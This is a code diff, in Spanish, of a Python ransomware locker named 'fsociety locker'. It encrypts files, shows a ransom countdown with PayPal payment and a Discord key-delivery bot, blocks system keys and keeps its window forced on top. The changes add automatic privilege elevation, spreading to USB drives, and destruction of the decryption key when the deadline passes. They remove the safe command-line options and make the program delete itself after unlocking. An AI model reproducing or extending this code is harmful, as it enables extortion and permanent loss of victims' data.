     def _sync_state(self):
-        """Relee config.json: cambios hechos desde OTRO proceso (bot aparte)."""
         if self.done:
             return
         if load_config():
@@ -1768,12 +2155,11 @@ class GUI:
                 if kind == "key":
                     self.key_shown = val
                     self._render_key(val)
-                    if UI_VERBOSE:
-                        self._line(f"[ bot ] clave entregada: {val}", "mid")
                     self._flash(0)
-                elif kind == "info":
-                    if UI_VERBOSE:
-                        self._line(f"[ bot ] {val}", "mid")
+                elif kind == "restore":
+                    self._start_unlock(val)
+                elif kind == "info" and UI_VERBOSE:
+                    self._line(f"[ bot ] {val}", "mid")
         except queue.Empty:
             pass
         self.root.after(400, self._poll_bot)
@@ -1795,11 +2181,10 @@ class GUI:
 
     def _use_key(self):
         if self.key_shown and not self.locking and not self.unlocking:
+            self.entry.config(state="normal")
             self.entry.delete(0, "end")
             self.entry.insert(0, self.key_shown)
             self._focus_entry()
-
-    # ---------------- teclado ----------------
 
     def _any_key(self, event):
         if self.done or self.unlocking:
@@ -1833,24 +2218,20 @@ class GUI:
         if UI_VERBOSE:
             self._line("  Alt+F4/Alt+Tab/Win bloqueados · Ctrl+Shift+Q sale", "dim")
 
-    # ---------------- barra ----------------
-
     def _barra(self, texto, pct=None):
         try:
             if pct is None:
                 self.barpos = (self.barpos + 1) % 24
-                bl = ["░"] * 24
+                bl = ["."] * 24
                 for k in range(6):
-                    bl[(self.barpos + k) % 24] = "█"
+                    bl[(self.barpos + k) % 24] = "#"
                 self.bar.config(text="  " + "".join(bl) + "  " + texto, fg=RD_MID)
             else:
                 llen = int(24 * pct)
-                self.bar.config(text="  " + "█" * llen + "░" * (24 - llen) + "  " + texto,
+                self.bar.config(text="  " + "#" * llen + "." * (24 - llen) + "  " + texto,
                                 fg=RD)
         except Exception:
             pass
-
-    # ---------------- hilos ----------------
 
     def _lock_worker(self):
         try:
@@ -1859,12 +2240,26 @@ class GUI:
         except Exception as e:
             self.q.put(("err", str(e)))
 
+    def _start_unlock(self, mk):
+        if self.unlocking or self.locking:
+            return
+        self.unlocking = True
+        STATE["mk"] = mk
+        self.status.config(text=">> ACCESS GRANTED <<", fg=RD)
+        self.entry.config(state="disabled")
+        self.root.update_idletasks()
+        if UI_VERBOSE:
+            self._line("")
+            self._line("restaurando archivos...", "mid")
+        threading.Thread(target=self._unlock_worker, daemon=True).start()
+
     def _unlock_worker(self):
         try:
-            n, f = unlock(self.targets, progress=lambda a, b: self.q.put(("uprog", (a, b))))
-            if n > 0 and ROTATE_ON_UNLOCK and not f:
-                STATE["key_shown"] = ""          # clave consumida
-                STATE["code"] = new_code()        # rotar para el proximo ataque
+            n, f = unlock(STATE.get("mk"),
+                          progress=lambda a, b: self.q.put(("uprog", (a, b))))
+            if n > 0 and not f and ROTATE_ON_UNLOCK:
+                STATE["key_shown"] = ""
+                STATE["code"] = new_code()
                 save_config()
             self.q.put(("udone", (n, f)))
         except Exception as e:
@@ -1877,14 +2272,14 @@ class GUI:
             while True:
                 kind, val = self.q.get_nowait()
                 if kind == "prog":
-                    self._barra(f"{val} archivos secuestrados")
+                    self._barra(f"{val} archivos cifrados")
                 elif kind == "done":
                     self.count = val
                     self.since = time.time()
                     self.locking = False
-                    self._barra(f"{val} archivos secuestrados", 1.0)
+                    self._barra(f"{val} archivos cifrados", 1.0)
                     if UI_VERBOSE:
-                        self._line(f"[ ok ] {val} archivos secuestrados.", "green")
+                        self._line(f"[ ok ] {val} archivos cifrados.", "green")
                     if self.pending:
                         p = self.pending
                         self.pending = None
@@ -1897,32 +2292,35 @@ class GUI:
                 elif kind == "udone":
                     n, f = val
                     self.unlocking = False
+                    self.entry.config(state="normal")
                     self._barra(f"restaurados {n}", 1.0)
                     if UI_VERBOSE:
                         self._line("")
                         self._line(f"[ ok ] {n} archivos restaurados.", "green")
-                        if f:
-                            self._line(f"[ !! ] {f} pendientes (reejecuta)", "red")
-                        self._line("[ ok ] el pueblo libre. nos vemos, friend.", "dim")
                     if f:
                         self.status.config(text=f"{f} pendientes - vuelve a ejecutar", fg=ACC)
                     else:
-                        self.root.after(1600, self._really_quit)
+                        self.status.config(text=">> LIBRE <<", fg=RD)
+                        self_destruct()
+                        self.root.after(1800, self._really_quit)
                 elif kind == "err":
                     self.locking = False
                     self._line(f"[ !! ] error: {val}", "red")
                 elif kind == "uerr":
                     self.unlocking = False
+                    self.entry.config(state="normal")
                     self._line(f"[ !! ] error: {val}", "red")
         except queue.Empty:
             pass
-        self.root.after(80, self._poll)
-
-    # ---------------- acciones ----------------
+        try:
+            self.root.after(80, self._poll)
+        except Exception:
+            pass
 
     def _pay(self):
         self.pay_mode = True
         try:
+            self.root.grab_release()
             self.root.attributes("-topmost", False)
         except Exception:
             pass
@@ -1930,8 +2328,6 @@ class GUI:
             webbrowser.open(pay_url(True))
         except Exception:
             pass
-        if UI_VERBOSE:
-            self._line("[ paypal ] abriendo el pago... ", "dim")
 
     def _verify(self):
         if getattr(self, "_verifying", False):
@@ -1942,15 +2338,12 @@ class GUI:
     def _spin(self, i, total):
         if self.done:
             return
-        frames = "|/-\\"
         if i >= total:
             self._verifying = False
-            self.status.config(text="Pago en revision -> se te dara la clave al confirmar", fg=RD)
-            if UI_VERBOSE:
-                self._line("[ ok ] pago pendiente de confirmacion.", "green")
+            self.status.config(text="pago en revision -> la clave se entrega al confirmar", fg=RD)
             self._focus_entry()
             return
-        self.status.config(text=f"verificando {frames[i % 4]}", fg=RD_DIM)
+        self.status.config(text=f"verificando {'|/-\\'[i % 4]}", fg=RD_DIM)
         self.root.after(170, lambda: self._spin(i + 1, total))
 
     def _blink(self):
@@ -1984,12 +2377,21 @@ class GUI:
             return
         el = int(time.time() - self.since)
         try:
-            self.top_timer.config(text=f"SECUESTRADO {el // 3600:02d}:{(el % 3600) // 60:02d}:{el % 60:02d}  ")
+            self.top_timer.config(
+                text=f"SECUESTRADO {el // 3600:02d}:{(el % 3600) // 60:02d}:{el % 60:02d}  ")
         except Exception:
             pass
         left = max(0, DEADLINE_H * 3600 - el)
+        if left == 0 and WIPE_ON_DEADLINE and not self.wiped and not self.unlocking:
+            self.wiped = True
+            wipe_key()
+            if UI_VERBOSE:
+                self._line("[ !! ] plazo vencido. la clave ya no abre nada.", "red")
         try:
-            self.deadline.config(text=f"oferta expira en {left // 3600:02d}:{(left % 3600) // 60:02d}:{left % 60:02d}")
+            self.deadline.config(
+                text=("plazo vencido" if left == 0 else
+                      f"oferta expira en {left // 3600:02d}:{(left % 3600) // 60:02d}:{left % 60:02d}"),
+                fg=RD if left == 0 else ACC)
         except Exception:
             pass
         self.root.after(1000, self._tick)
@@ -2007,6 +2409,10 @@ class GUI:
                     if fg == h:
                         self.pay_mode = False
                         self.root.attributes("-topmost", True)
+                        try:
+                            self.root.grab_set()
+                        except Exception:
+                            pass
                         force_foreground(self.root)
                 else:
                     self.root.attributes("-topmost", True)
@@ -2018,8 +2424,6 @@ class GUI:
             pass
         self.root.after(600, self._watchdog)
 
-    # ---------------- enviar ----------------
-
     def submit(self, event=None):
         if self.done or self.unlocking:
             return
@@ -2028,180 +2432,99 @@ class GUI:
             return
         if self.locking:
             self.pending = val
-            self.status.config(text="espera... terminando de secuestrar", fg=RD_DIM)
+            self.status.config(text="espera... terminando", fg=RD_DIM)
             return
-        if val.lower() == cur_code().lower():
-            self.unlocking = True
-            self.status.config(text=">> ACCESS GRANTED <<", fg=RD)
-            self.entry.config(state="disabled")
-            self.root.update_idletasks()
-            if UI_VERBOSE:
-                self._line("")
-                self._line("restaurando archivos...", "mid")
-            threading.Thread(target=self._unlock_worker, daemon=True).start()
-        else:
-            self.attempts += 1
-            msg = f">> ACCESS DENIED <<  ({self.attempts})"
-            if self.attempts == 3:
-                msg += f"   pista: {len(cur_code())} letras, '{cur_code()[0].upper()}...'"
-            self.status.config(text=msg, fg=ACC)
-            self.entry.delete(0, "end")
-            try:
-                self.root.bell()
-            except Exception:
-                pass
+        mk = try_code(val)
+        if mk is None and _load_meta() is None and val.lower() == cur_code().lower():
+            mk = STATE.get("mk")
+        if mk is not None:
+            self._start_unlock(mk)
+            return
+        self.attempts += 1
+        msg = f">> ACCESS DENIED <<  ({self.attempts})"
+        if self.attempts == 3:
+            msg += f"   pista: {len(cur_code())} letras, '{cur_code()[0].upper()}...'"
+        self.status.config(text=msg, fg=ACC)
+        self.entry.delete(0, "end")
+        try:
+            self.root.bell()
+        except Exception:
+            pass
 
     def _hard_close(self):
+        if self.locking:
+            flush_manifest()
         self.done = True
         self._really_quit()
 
     def _really_quit(self):
+        self.done = True
         if HIDE_TASKBAR:
             taskbar(True)
         try:
             self.root.grab_release()
         except Exception:
             pass
-        self.root.destroy()
+        try:
+            self.root.destroy()
+        except Exception:
+            pass
+
+
+def single_instance() -> bool:
+    global _MUTEX
+    if os.name != "nt":
+        return True
+    try:
+        k32 = ctypes.WinDLL("kernel32", use_last_error=True)
+        k32.CreateMutexW.restype = ctypes.c_void_p
+        k32.CreateMutexW.argtypes = [ctypes.c_void_p, ctypes.c_int, ctypes.c_wchar_p]
+        _MUTEX = k32.CreateMutexW(None, 0, "Local\\fsociety_locker")
+        return ctypes.get_last_error() != 183
+    except Exception:
+        return True
 
 
 def gui_main(targets, already_locked, count=0, since=None):
     try:
         import tkinter as tk
+        try:
+            ctypes.windll.shcore.SetProcessDpiAwareness(2)
+        except Exception:
+            pass
     except ImportError:
-        print("tkinter no disponible.")
+        if not already_locked:
+            lock(targets)
         return
     ensure_assets()
     if BLOCK_WIN_KEY:
         start_key_blocker()
-    if BOT_AUTOSTART:
-        start_bot()
+    start_bot()
     root = tk.Tk()
     GUI(root, targets, already_locked, count, since)
     root.mainloop()
 
 
-# ===========================================================
-# 10) CLI
-# ===========================================================
 def main():
-    global CODE
-    ap = argparse.ArgumentParser(description="fsociety locker v9")
-    ap.add_argument("--unlock", action="store_true")
-    ap.add_argument("--gui", action="store_true")
-    ap.add_argument("--bot", action="store_true")
-    ap.add_argument("--rescue", action="store_true")
-    ap.add_argument("--verify", action="store_true")
-    ap.add_argument("--dry-run", action="store_true")
-    ap.add_argument("--no-gui", action="store_true")
-    ap.add_argument("--rebuild", action="store_true")
-    ap.add_argument("--install", action="store_true")
-    ap.add_argument("--uninstall", action="store_true")
-    ap.add_argument("--taskbar-on", action="store_true")
-    ap.add_argument("--force", action="store_true")
-    ap.add_argument("--code", default=None)
-    ap.add_argument("--target", action="append")
-    ap.add_argument("file", nargs="?", default=None)
-    args = ap.parse_args()
-
     load_config(force=True)
-    if args.code:
-        CODE = args.code
-        STATE["code"] = args.code
-        save_config()
-    targets = [Path(t) for t in args.target] if args.target else TARGETS
-
-    if args.taskbar_on:
-        taskbar(True)
-        print("[fsociety] barra de tareas restaurada.")
-        return
-
-    if args.install:
-        BASE.mkdir(parents=True, exist_ok=True)
-        try:
-            shutil.copy2(Path(__file__).resolve(), SELFCOPY)
-        except Exception:
-            pass
-        print("[fsociety] inicio automatico instalado." if install_startup()
-              else "[fsociety] no se pudo instalar el inicio.")
-        return
-
-    if args.uninstall:
-        print("[fsociety] quitado del inicio." if uninstall_startup()
-              else "[fsociety] nada que quitar.")
-        return
-
-    if args.bot:
-        b = DiscordBot(DISCORD_TOKEN,
-                       on_key=lambda c: BOT_Q.put(("key", c)),
-                       on_info=lambda t: BOT_Q.put(("info", t)))
-        yo = b.quien_soy()
-        if not yo:
-            print("[bot] token invalido o sin conexion.")
+    if os.name == "nt" and ELEVATE and not is_admin():
+        if elevate():
             return
-        print(f"[bot] conectado como {yo.get('username')}. escribe !code / !setcode")
-        b.correr()
-        return
-
-    if args.rebuild:
-        ensure_assets(force=True)
-        print("[fsociety] icono, cara y QR regenerados (rojo).")
-        return
-
-    if args.rescue:
-        print(f"[fsociety] restaurados {rescue_scan(targets)} archivos.")
-        return
-
-    if args.unlock:
-        n, f = unlock(targets)
-        print(f"[fsociety] restaurados {n} archivos. pendientes: {f}")
-        return
-
-    if args.verify:
-        items, _ = _load_manifest()
-        if not items:
-            print("[fsociety] no hay manifest (nada secuestrado).")
-            return
-        mal = 0
-        for item in items:
-            d, ln, on = item[0], item[1], item[2]
-            sz = item[3] if len(item) > 3 else -1
-            lp = Path(d) / ln
-            if not lp.exists():
-                print(f"  falta   : {lp}")
-                mal += 1
-            elif sz >= 0 and _size(lp) != sz:
-                print(f"  tamano  : {lp} ({_size(lp)} != {sz})")
-                mal += 1
-        print(f"[fsociety] {len(items)} entradas, {mal} con problemas.")
-        return
-
-    if args.dry_run:
-        n = 0
-        for p in iter_files(targets):
-            print(p)
-            n += 1
-        print(f"--- {n} archivos serian secuestrados ---")
+    targets = list(TARGETS)
+    if SPREAD_USB:
+        targets += usb_targets()
+    if not single_instance():
         return
 
     if MANIFEST.exists():
         try:
-            data = json.loads(MANIFEST.read_text(encoding="utf-8"))
-            count, since = data.get("n", 0), data.get("t", time.time())
+            d = json.loads(MANIFEST.read_text(encoding="utf-8"))
+            count, since = int(d.get("n", 0)), float(d.get("t", time.time()))
         except Exception:
             count, since = 0, time.time()
         already = True
     else:
         already, count, since = False, 0, time.time()
-
-    if args.no_gui:
-        if not already:
-            print(f"[fsociety] {lock(targets)} archivos secuestrados.")
-        return
-
-    if not args.force and not single_instance():
-        print("[fsociety] ya hay una instancia corriendo.")
-        return
 
     gui_main(targets, already, count, since)
 
